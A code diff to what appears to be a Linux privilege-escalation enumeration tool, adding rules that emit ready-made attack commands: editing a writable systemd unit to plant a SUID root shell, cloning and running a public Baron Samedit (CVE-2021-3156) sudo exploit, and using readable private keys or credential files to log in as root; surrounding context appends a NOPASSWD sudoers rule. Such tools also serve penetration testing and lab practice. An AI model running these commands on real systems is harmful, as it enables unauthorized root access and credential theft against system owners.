@@ -202,6 +202,15 @@ def rule_writable(ev: dict) -> list[Finding]:
                 severity="critical", confidence="firm",
                 summary="Add a NOPASSWD rule for your user.",
                 commands=[f"echo '$(whoami) ALL=(ALL) NOPASSWD: ALL' >> {p}", "sudo /bin/bash"]))
+        elif "/systemd/" in p or p.endswith((".service", ".timer")):
+            out.append(Finding(
+                id=f"writable-unit-{_basename(p)}", title=f"writable systemd unit {p} -> root",
+                severity="high", confidence="likely",
+                summary=f"You can edit {p}; point its ExecStart at your payload, then it runs as root "
+                        "when the unit (or its timer) next starts.",
+                commands=[f"# set in {p}:  ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash'",
+                          "sudo systemctl daemon-reload 2>/dev/null; systemctl start $(basename "
+                          + p + ") 2>/dev/null", "# or wait for its trigger, then: /tmp/rootbash -p"]))
     # cross-reference: a cron-run script that is writable
     cron_paths = _cron_script_paths(ev)
     writable_set = {w.split()[0] for w in writable}
@@ -354,8 +363,48 @@ def _ver_tuple(rel: str) -> tuple[int, int, int] | None:
     return tuple(int(x) for x in m.groups()) if m else None  # type: ignore
 
 
-RULES = [rule_sudo, rule_suid, rule_caps, rule_writable, rule_cron,
-         rule_groups, rule_nfs, rule_kernel]
+def rule_sudo_version(ev: dict) -> list[Finding]:
+    ver = ev.get("sudover")
+    t = _ver_tuple(ver) if ver else None
+    if not t:
+        return []
+    # Baron Samedit (CVE-2021-3156): 1.8.2-1.8.31p2 and 1.9.0-1.9.5p1; patched 1.9.5p2.
+    if (1, 8, 2) <= t <= (1, 8, 31) or (1, 9, 0) <= t <= (1, 9, 5):
+        return [Finding(
+            id="sudo-baron-samedit", title=f"sudo {ver} — likely Baron Samedit (CVE-2021-3156)",
+            severity="high", confidence="likely",
+            summary=f"sudo {ver} is in the Baron Samedit range; a heap overflow via `sudoedit -s` gives root "
+                    "to any local user, no sudo rights needed.",
+            commands=["# build the PoC on a matching target, e.g.:",
+                      "git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./sudo-hax-me-a-sandwich"],
+            notes=["Patched in 1.8.31p2 / 1.9.5p2 — confirm the exact patch level (the `pN` suffix)."],
+            refs=["https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-heap-based-overflow-sudo.txt"])]
+    return []
+
+
+def rule_creds(ev: dict) -> list[Finding]:
+    out: list[Finding] = []
+    for path in ev.get("creds", []) or []:
+        p = path.split()[0]
+        base = _basename(p)
+        if base.startswith("id_") or base.endswith(".pem"):
+            out.append(Finding(
+                id=f"cred-key-{base}", title=f"readable private key: {p}",
+                severity="medium", confidence="likely",
+                summary=f"You can read {p}. SSH in as its owner (often root or another user), "
+                        "or reuse the key elsewhere.",
+                commands=[f"chmod 600 {p}; ssh -i {p} root@TARGET"]))
+        else:
+            out.append(Finding(
+                id=f"cred-file-{base}", title=f"readable credential file: {p}",
+                severity="medium", confidence="possible",
+                summary=f"{p} commonly holds secrets; grep it for passwords, DB creds, or API keys "
+                        "and try them for su/ssh/service logins."))
+    return out
+
+
+RULES = [rule_sudo, rule_sudo_version, rule_suid, rule_caps, rule_writable, rule_cron,
+         rule_groups, rule_nfs, rule_creds, rule_kernel]
 
 
 def analyze(ev: dict) -> list[Finding]:
